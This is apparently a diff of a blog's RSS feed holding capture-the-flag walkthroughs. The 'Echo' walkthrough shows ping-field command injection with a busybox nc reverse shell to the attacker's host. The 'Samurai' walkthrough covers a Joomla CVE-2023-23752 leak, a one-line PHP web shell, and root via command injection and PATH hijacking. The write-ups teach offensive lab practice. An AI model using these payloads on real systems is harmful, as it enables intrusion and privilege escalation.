+<h3 id="ping-functionality">Ping Functionality</h3>
+<p>Before attempting injection, I verified that the ping form actually executed commands on the target by monitoring traffic on my machine.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>sudo tcpdump -i virbr0 -v
+</span></span></code></pre></div><p>The target successfully pinged my host from the web interface.</p>
+<p><img alt="Ping test" loading="lazy" src="/images/hmv/echo/tcpdump.png"></p>
+<p><img alt="Ping response" loading="lazy" src="/images/hmv/echo/ping.png"></p>
+<hr>
+<h3 id="command-injection">Command Injection</h3>
+<p>The ping input was passed to a shell command, so I tested for command injection.</p>
+<p>The application used a blacklist that blocked semicolons and backticks.</p>
+<p><img alt="Filtered input" loading="lazy" src="/images/hmv/echo/filter.png"></p>
+<p>However, other shell metacharacters were still accepted, such as the pipe character <code>|</code> and <code>&amp;</code>.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>127.0.0.1 | id
+</span></span></code></pre></div><p>The command executed successfully.</p>
+<p><img alt="Command injection" loading="lazy" src="/images/hmv/echo/command_inject.png"></p>
+<p>The target also had <code>busybox</code> available.</p>
+<p><img alt="Busybox" loading="lazy" src="/images/hmv/echo/which_busybox.png"></p>
+<hr>
+<h2 id="initial-access">Initial Access</h2>
+<p>With command execution confirmed, I used <code>busybox nc</code> to spawn a reverse shell through the vulnerable ping field.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>127.0.0.1 | busybox nc 192.168.122.1 4444 -e /bin/sh
+</span></span></code></pre></div><p>The payload connected back to my listener and provided a shell as <strong>www-data</strong>.</p>
+<p><img alt="Reverse shell" loading="lazy" src="/images/hmv/echo/rev.png"></p>
+<hr>
+<h2 id="privilege-escalation">Privilege Escalation</h2>
+<h3 id="www-data--clara">www-data → clara</h3>
+<p>The <code>config.php</code> file referenced in the developer note contained credentials for Clara&rsquo;s database account.</p>
+<p><img alt="config.php" loading="lazy" src="/images/hmv/echo/config_php.png"></p>
+<p>No database service was running, so the credentials could not be used for their intended purpose. I tested them against the system account instead.</p>
+<p>The credentials worked.</p>
+<p><img alt="su clara" loading="lazy" src="/images/hmv/echo/su_clara.png"></p>
+<hr>
+<h3 id="enumerating-clara">Enumerating Clara</h3>
+<p>Clara was a member of the <strong>devs</strong> group, matching the information from the developer note.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>groups
+</span></span></code></pre></div><p><img alt="Clara groups" loading="lazy" src="/images/hmv/echo/clara_groups.png"></p>
+<p>Checking the local accounts showed only the default Ubuntu user, <code>clara</code>, and <code>root</code>.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>cat /etc/passwd | grep sh$
+</span></span></code></pre></div><p><img alt="Users" loading="lazy" src="/images/hmv/echo/users.png"></p>
+<p><code>doas</code> was not available on the machine.</p>
+<p>From the reverse shell, sudo did not show the expected permissions. The reason was group membership: the new group was only applied in a fresh login session. After connecting over SSH as Clara, the sudo rule was visible.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>ssh clara@echo.hmv
+</span></span><span style="display:flex;"><span>sudo -l
+</span></span></code></pre></div><p><img alt="sudo permissions" loading="lazy" src="/images/hmv/echo/sudo_clara.png"></p>
+<p>Clara could run the following binary as root without a password:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>/usr/local/bin/echo-report
+</span></span></code></pre></div><hr>
+<h3 id="devs-group--root">devs group → root</h3>
+<p>Since Clara belonged to <code>devs</code>, I searched for files associated with that group.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>find / -group devs 2&gt;/dev/null
+</span></span></code></pre></div><p>The search revealed <code>/opt/echo</code>, a directory that Clara could write to.</p>
+<p><img alt="devs group files" loading="lazy" src="/images/hmv/echo/find_dev_group_files.png"></p>
+<p>Inspecting the report utility showed that it executed a Python script.</p>
+<p><img alt="echo-report" loading="lazy" src="/images/hmv/echo/echo_reporter.png"></p>
+<p>The script contained the <code>run_report()</code> function.</p>
+<p><img alt="reporter.py" loading="lazy" src="/images/hmv/echo/reposter_py.png"></p>
+<p>Because the script was writable by the <code>devs</code> group, I replaced its contents with a payload that spawned a shell.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-python" data-lang="python"><span style="display:flex;"><span><span style="color:#f92672">import</span> os
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span><span style="color:#66d9ef">def</span> <span style="color:#a6e22e">run_report</span>():
+</span></span><span style="display:flex;"><span>    os<span style="color:#f92672">.</span>execl(<span style="color:#e6db74">&#34;/bin/sh&#34;</span>, <span style="color:#e6db74">&#34;sh&#34;</span>)
+</span></span></code></pre></div><p><img alt="Modified script" loading="lazy" src="/images/hmv/echo/new_reposter.png"></p>
+<p>Running the report utility through sudo executed the modified script as root.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>sudo /usr/local/bin/echo-report
+</span></span></code></pre></div><p><img alt="Root shell" loading="lazy" src="/images/hmv/echo/sudo_echo_reporter.png"></p>
+<p>Root access was obtained.</p>
+<hr>
+<h2 id="credentials">Credentials</h2>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>SSH:
+</span></span><span style="display:flex;"><span>    clara:EchoSummer2026!
+</span></span></code></pre></div><hr>
+<h2 id="flags">Flags</h2>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>user:HMV{7e3a91c4b2d840f6a1e582c39d04b6a8}
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>root:HMV{5c1b82e9f403d7a86b2914c03e87d19f}
+</span></span></code></pre></div>]]></content:encoded>
     </item>
-    
     <item>
       <title>Samurai - Walkthrough</title>
       <link>https://nvru.github.io/walkthrough/hsm/samurai/</link>
       <pubDate>Sun, 26 Jul 2026 00:00:00 +0000</pubDate>
-      
       <guid>https://nvru.github.io/walkthrough/hsm/samurai/</guid>
-      
-      <description>&lt;h2 id=&#34;overview&#34;&gt;Overview&lt;/h2&gt;
-&lt;ul&gt;
-&lt;li&gt;&lt;strong&gt;Attacker IP:&lt;/strong&gt; &lt;code&gt;10.200.74.40&lt;/code&gt;&lt;/li&gt;
-&lt;li&gt;&lt;strong&gt;Target Machine IP:&lt;/strong&gt; &lt;code&gt;10.1.22.42&lt;/code&gt;&lt;/li&gt;
-&lt;/ul&gt;
-&lt;p&gt;The objective was to enumerate the target, identify exposed services, gain initial access by exploiting a vulnerable Joomla installation (CVE-2023-23752), and escalate privileges by abusing a vulnerable backup binary that could be executed as root.&lt;/p&gt;
-&lt;hr&gt;
-&lt;h2 id=&#34;port-scanning&#34;&gt;Port Scanning&lt;/h2&gt;
-&lt;h3 id=&#34;rustscan&#34;&gt;RustScan&lt;/h3&gt;
-&lt;div class=&#34;highlight&#34;&gt;&lt;pre tabindex=&#34;0&#34; style=&#34;color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;&#34;&gt;&lt;code class=&#34;language-bash&#34; data-lang=&#34;bash&#34;&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;rustscan -a 10.1.22.42 -- -sC -sV -A -oN nmap/rust
-&lt;/span&gt;&lt;/span&gt;&lt;/code&gt;&lt;/pre&gt;&lt;/div&gt;&lt;h3 id=&#34;results&#34;&gt;Results&lt;/h3&gt;
-&lt;div class=&#34;highlight&#34;&gt;&lt;pre tabindex=&#34;0&#34; style=&#34;color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;&#34;&gt;&lt;code class=&#34;language-text&#34; data-lang=&#34;text&#34;&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;PORT   STATE SERVICE VERSION
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;22/tcp open  ssh     OpenSSH 8.9p1 Ubuntu
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;80/tcp open  http    Apache httpd 2.4.52 (Ubuntu)
-&lt;/span&gt;&lt;/span&gt;&lt;/code&gt;&lt;/pre&gt;&lt;/div&gt;&lt;p&gt;Only two services were exposed:&lt;/p&gt;</description>
-      
+      <description>Walkthrough for the Samurai machine.</description>
+      <content:encoded><![CDATA[<h2 id="overview">Overview</h2>
+<ul>
+<li><strong>Attacker IP:</strong> <code>10.200.74.40</code></li>
+<li><strong>Target Machine IP:</strong> <code>10.1.22.42</code></li>
+</ul>
+<p>The objective was to enumerate the target, identify exposed services, gain initial access by exploiting a vulnerable Joomla installation (CVE-2023-23752), and escalate privileges by abusing a vulnerable backup binary that could be executed as root.</p>
+<hr>
+<h2 id="port-scanning">Port Scanning</h2>
+<h3 id="rustscan">RustScan</h3>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>rustscan -a 10.1.22.42 -- -sC -sV -A -oN nmap/rust
+</span></span></code></pre></div><h3 id="results">Results</h3>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>PORT   STATE SERVICE VERSION
+</span></span><span style="display:flex;"><span>22/tcp open  ssh     OpenSSH 8.9p1 Ubuntu
+</span></span><span style="display:flex;"><span>80/tcp open  http    Apache httpd 2.4.52 (Ubuntu)
+</span></span></code></pre></div><p>Only two services were exposed:</p>
+<ul>
+<li>SSH on port <strong>22</strong></li>
+<li>Apache HTTP Server on port <strong>80</strong></li>
+</ul>
+<p>Since SSH generally requires valid credentials, the web service became the primary attack surface.</p>
+<hr>
+<h2 id="enumeration">Enumeration</h2>
+<h3 id="http-enumeration">HTTP Enumeration</h3>
+<p>Browsing to the web server displayed a simple page about Samurai swords.</p>
+<p><img alt="HTTP" loading="lazy" src="/images/hsm/samurai/http.png"></p>
+<p>Checking the page source did not reveal anything interesting, so I continued with automated enumeration.</p>
+<hr>
+<h3 id="nikto">Nikto</h3>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>nikto -h http://10.1.22.42/
+</span></span></code></pre></div><p>Nikto reported a few missing security headers and that the Apache version appeared outdated, but nothing immediately exploitable.</p>
+<p>The scan did not reveal hidden files or vulnerable CGI scripts, so I proceeded with directory enumeration.</p>
+<hr>
+<h3 id="directory-enumeration">Directory Enumeration</h3>
+<p>Using a directory brute-force tool revealed two interesting files:</p>
+<ul>
+<li><code>LICENSE.txt</code></li>
+<li><code>README.txt</code></li>
+</ul>
+<p><img alt="Directory Enumeration" loading="lazy" src="/images/hsm/samurai/dir_brute.png"></p>
+<p>Opening the files showed they belonged to a Joomla installation.</p>
+<p><img alt="License" loading="lazy" src="/images/hsm/samurai/license.png"></p>
+<p><img alt="README" loading="lazy" src="/images/hsm/samurai/readme.png"></p>
+<p>The README identified the CMS as <strong>Joomla 4.2.x</strong>.</p>
+<p><img alt="Joomla Version" loading="lazy" src="/images/hsm/samurai/joomla_version.png"></p>
+<hr>
+<h3 id="cve-2023-23752">CVE-2023-23752</h3>
+<p>After identifying the Joomla version, I searched for known vulnerabilities affecting it.</p>
+<p>I found <strong>CVE-2023-23752</strong>, an unauthenticated information disclosure vulnerability affecting Joomla 4.0.0 through 4.2.7.</p>
+<p>Reference:</p>
+<ul>
+<li><a href="https://www.exploit-db.com/exploits/51334">https://www.exploit-db.com/exploits/51334</a></li>
+</ul>
+<p>Running the exploit successfully leaked sensitive configuration data.</p>
+<p><img alt="Exploit" loading="lazy" src="/images/hsm/samurai/exploit.png"></p>
+<p>The response exposed the database configuration:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>DB type: mysqli
+</span></span><span style="display:flex;"><span>DB host: localhost
+</span></span><span style="display:flex;"><span>DB user: joomla425
+</span></span><span style="display:flex;"><span>DB password: Pa847word987@Joomla456
+</span></span><span style="display:flex;"><span>DB name: Dbjoomla
+</span></span><span style="display:flex;"><span>DB prefix: iemj4_
+</span></span></code></pre></div><p>It also revealed the Joomla administrator username:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>Miyamoto
+</span></span></code></pre></div><hr>
+<h3 id="administrator-login">Administrator Login</h3>
+<p>During directory enumeration I had also discovered the administrator panel.</p>
+<pre tabindex="0"><code>http://10.1.22.42/administrator
+</code></pre><p>The login page was accessible.</p>
+<p><img alt="Login Page" loading="lazy" src="/images/hsm/samurai/login_page.png"></p>
+<p>Using the leaked credentials successfully authenticated to the Joomla administrator dashboard.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>Username: Miyamoto
+</span></span><span style="display:flex;"><span>Password: Pa847word987@Joomla456
+</span></span></code></pre></div><hr>
+<h2 id="initial-access">Initial Access</h2>
+<p>With administrator access, uploading a web shell was straightforward.</p>
+<p>Navigate to:</p>
+<pre tabindex="0"><code>System
+    → Site Templates
+</code></pre><p><img alt="System" loading="lazy" src="/images/hsm/samurai/system.png"></p>
+<p><img alt="Site Templates" loading="lazy" src="/images/hsm/samurai/site_templates.png"></p>
+<p>Only one template was present.</p>
+<p><img alt="Template" loading="lazy" src="/images/hsm/samurai/template.png"></p>
+<p>Instead of modifying <code>index.php</code>, I edited another template file to avoid breaking the main page.</p>
+<p>The following PHP payload was inserted:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-php" data-lang="php"><span style="display:flex;"><span><span style="color:#f92672">&lt;?=</span><span style="color:#e6db74">`$_GET[0]`</span><span style="color:#75715e">?&gt;</span><span style="color:#960050;background-color:#1e0010">
+</span></span></span></code></pre></div><p><img alt="Template Source" loading="lazy" src="/images/hsm/samurai/template_src.png"></p>
+<p>After saving the template, arbitrary commands could be executed through the browser.</p>
+<p><img alt="id www-data" loading="lazy" src="/images/hsm/samurai/id_suc.png"></p>
+<p>Using the web shell, I spawned a reverse shell.</p>
+<p><img alt="Reverse Shell" loading="lazy" src="/images/hsm/samurai/rev_shell.png"></p>
+<p>Once connected, I upgraded the shell.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>script -q /dev/null
+</span></span><span style="display:flex;"><span>bash -i
+</span></span></code></pre></div><p>Background the shell:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>CTRL + Z
+</span></span></code></pre></div><p>Then fix the terminal:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>stty raw -echo; fg
+</span></span></code></pre></div><p>Press <strong>Enter</strong> twice.</p>
+<hr>
+<h2 id="privilege-escalation">Privilege Escalation</h2>
+<h3 id="www-data--root">www-data → root</h3>
+<p>The first thing I checked was the sudo permissions.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>sudo -l
+</span></span></code></pre></div><p><img alt="Sudo Permissions" loading="lazy" src="/images/hsm/samurai/sudo_perm.png"></p>
+<p>The output showed that <code>www-data</code> could execute the following binary as root without supplying a password.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>/opt/backup/DbMaria
+</span></span></code></pre></div><p>The binary itself had the SUID bit set.</p>
+<p><img alt="File Permissions" loading="lazy" src="/images/hsm/samurai/file_perm.png"></p>
+<p>Checking its properties showed that it was <strong>not stripped</strong>, making it easier to inspect.</p>
+<p><img alt="Not Stripped" loading="lazy" src="/images/hsm/samurai/not_stripped.png"></p>
+<p>Running <code>strings</code> against the binary revealed several interesting functions, including <code>setuid()</code> and <code>system()</code>.</p>
+<p><img alt="Strings" loading="lazy" src="/images/hsm/samurai/strings.png"></p>
+<p>Among the extracted strings was the command executed by the program:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>mariadb-dump --socket=/run/mysqld/mysqld.sock -u root %s &gt; /tmp/backup.sql
+</span></span></code></pre></div><p>Notice that the database name supplied by the user is inserted directly into the command without sanitization.</p>
+<p>This makes the binary vulnerable to <strong>command injection</strong>.</p>
+<hr>
+<h3 id="command-injection">Command Injection</h3>
+<p>Inspecting the binary with <code>strings</code> revealed the following command:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>mariadb-dump --socket=/run/mysqld/mysqld.sock -u root %s &gt; /tmp/backup.sql
+</span></span></code></pre></div><p>The database name provided by the user is inserted directly into the command without any sanitization before being passed to <code>system()</code>. This makes the binary vulnerable to command injection.</p>
+<p>There are two different ways to abuse this binary.</p>
+<h4 id="method-1---injecting-commands">Method 1 - Injecting Commands</h4>
+<p>The easiest method is to inject a command into the database name. Since the input is passed directly to the shell, a semicolon (<code>;</code>) can be used to terminate the original <code>mariadb-dump</code> command and execute a new one.</p>
+<p>For example:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>sudo /opt/backup/DbMaria <span style="color:#e6db74">&#39;;bash -i&#39;</span>
+</span></span></code></pre></div><p>or</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>sudo /opt/backup/DbMaria <span style="color:#e6db74">&#39;;bash -i;&#39;</span>
+</span></span></code></pre></div><p>The database dump will fail, but the injected <code>bash -i</code> command is executed as <strong>root</strong>, giving an interactive root shell.</p>
+<p>There is actually no need for the trailing semicolon after <code>bash -i</code>; I simply used it out of habit. The exploit works either way.</p>
+<p><img alt="First Sudo Method" loading="lazy" src="/images/hsm/samurai/sudo_first.png"></p>
+<hr>
+<h4 id="method-2---path-hijacking">Method 2 - PATH Hijacking</h4>
+<p>Another interesting observation is that the binary executes <code>mariadb-dump</code> without using its absolute path.</p>
+<p>Because of that, it is possible to hijack the <code>PATH</code> variable and force the binary to execute our own malicious program instead.</p>
+<p>First, create a fake <code>mariadb-dump</code> executable.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>echo <span style="color:#e6db74">&#39;bash -i&#39;</span> &gt; /tmp/mariadb-dump
+</span></span><span style="display:flex;"><span>chmod +x /tmp/mariadb-dump
+</span></span></code></pre></div><p>Then prepend <code>/tmp</code> to the <code>PATH</code>.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>export PATH<span style="color:#f92672">=</span>/tmp:$PATH
+</span></span></code></pre></div><p>Finally, execute the binary.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>/opt/backup/DbMaria nvru
+</span></span></code></pre></div><p><img alt="Second Sudo Method" loading="lazy" src="/images/hsm/samurai/second_way.png"></p>
+<p>This successfully spawns a root shell. If the shell appears without any output, simply restore standard output by running:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>exec 1&gt;/dev/tty
+</span></span></code></pre></div><p><img alt="Second Fix" loading="lazy" src="/images/hsm/samurai/second_fix.png"></p>
+<p>One interesting thing I noticed while testing is that this second method only works when executing the binary directly.</p>
+<p>Initially, I focused on this binary because <code>sudo -l</code> allowed me to run it as root. However, if the binary is executed with <code>sudo</code>, this technique fails because <code>sudo</code> resets the environment and uses its own secure <code>PATH</code>. As a result, the fake <code>mariadb-dump</code> in <code>/tmp</code> is never executed.</p>
+<p><img alt="Second Sudo Method" loading="lazy" src="/images/hsm/samurai/sudo_secon.png"></p>
+<p>The first method, however, works perfectly with <code>sudo</code> because it doesn&rsquo;t rely on the environment at all. Instead, it abuses the application&rsquo;s unsanitized input, causing <code>system()</code> to execute the injected command directly as root.</p>
+<hr>
+<h2 id="user-flag">User Flag</h2>
+<p>To locate the user flag, I searched the filesystem.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>find / -type f -name user.txt 2&gt;/dev/null
+</span></span></code></pre></div><p><img alt="User Flag" loading="lazy" src="/images/hsm/samurai/found_user_flag.png"></p>
+<hr>
+<h2 id="credentials">Credentials</h2>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>Miyamoto:Pa847word987@Joomla456
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>DB User: joomla425
+</span></span><span style="display:flex;"><span>DB Password: Pa847word987@Joomla456
+</span></span></code></pre></div><hr>
+<h2 id="flags">Flags</h2>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>user:flag{Tachi_794–1185}
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>root:flag{Katana_1603–1868}
+</span></span></code></pre></div>]]></content:encoded>
     </item>
-    
     <item>
       <title>Chronos - Walkthrough</title>
       <link>https://nvru.github.io/walkthrough/vulnhub/chronos/</link>
       <pubDate>Sun, 19 Jul 2026 00:00:00 +0000</pubDate>
-      
       <guid>https://nvru.github.io/walkthrough/vulnhub/chronos/</guid>
-      
-      <description>&lt;h2 id=&#34;chronos---walkthrough&#34;&gt;Chronos - Walkthrough&lt;/h2&gt;
-&lt;h2 id=&#34;overview&#34;&gt;Overview&lt;/h2&gt;
-&lt;ul&gt;
-&lt;li&gt;&lt;strong&gt;Attacker IP:&lt;/strong&gt; &lt;code&gt;10.151.249.142&lt;/code&gt;&lt;/li&gt;
-&lt;li&gt;&lt;strong&gt;Target Machine IP:&lt;/strong&gt; &lt;code&gt;10.151.249.111&lt;/code&gt;&lt;/li&gt;
-&lt;/ul&gt;
-&lt;p&gt;The objective was to enumerate the target, identify exposed services, gain initial access through a &lt;strong&gt;command injection vulnerability&lt;/strong&gt;, and escalate privileges by exploiting a vulnerable &lt;strong&gt;express-fileupload&lt;/strong&gt; application running on an internal service.&lt;/p&gt;
-&lt;p&gt;&lt;img src=&#34;https://nvru.github.io/images/vulnhub/chronos/vm.png&#34; alt=&#34;Machine information&#34;&gt;&lt;/p&gt;
-&lt;hr&gt;
-&lt;h2 id=&#34;port-scanning&#34;&gt;Port Scanning&lt;/h2&gt;
-&lt;h3 id=&#34;rustscan&#34;&gt;RustScan&lt;/h3&gt;
-&lt;div class=&#34;highlight&#34;&gt;&lt;pre tabindex=&#34;0&#34; style=&#34;color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;&#34;&gt;&lt;code class=&#34;language-bash&#34; data-lang=&#34;bash&#34;&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;rustscan -a 10.151.249.111
-&lt;/span&gt;&lt;/span&gt;&lt;/code&gt;&lt;/pre&gt;&lt;/div&gt;&lt;h3 id=&#34;results&#34;&gt;Results&lt;/h3&gt;
-&lt;div class=&#34;highlight&#34;&gt;&lt;pre tabindex=&#34;0&#34; style=&#34;color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;&#34;&gt;&lt;code class=&#34;language-text&#34; data-lang=&#34;text&#34;&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;Open 10.151.249.111:22
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;Open 10.151.249.111:80
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;Open 10.151.249.111:8000
-&lt;/span&gt;&lt;/span&gt;&lt;/code&gt;&lt;/pre&gt;&lt;/div&gt;&lt;p&gt;To gather additional information, I performed a full Nmap scan.&lt;/p&gt;
-&lt;div class=&#34;highlight&#34;&gt;&lt;pre tabindex=&#34;0&#34; style=&#34;color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;&#34;&gt;&lt;code class=&#34;language-bash&#34; data-lang=&#34;bash&#34;&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;sudo nmap -sSCV -A -p22,80,3306,8080 -oN nmap/ports 10.151.249.111
-&lt;/span&gt;&lt;/span&gt;&lt;/code&gt;&lt;/pre&gt;&lt;/div&gt;&lt;h3 id=&#34;nmap-output&#34;&gt;Nmap Output&lt;/h3&gt;
-&lt;div class=&#34;highlight&#34;&gt;&lt;pre tabindex=&#34;0&#34; style=&#34;color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;&#34;&gt;&lt;code class=&#34;language-text&#34; data-lang=&#34;text&#34;&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;Starting Nmap 7.99 ( https://nmap.org ) at 2026-05-26 00:07 +0200
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;Nmap scan report for 10.151.249.111
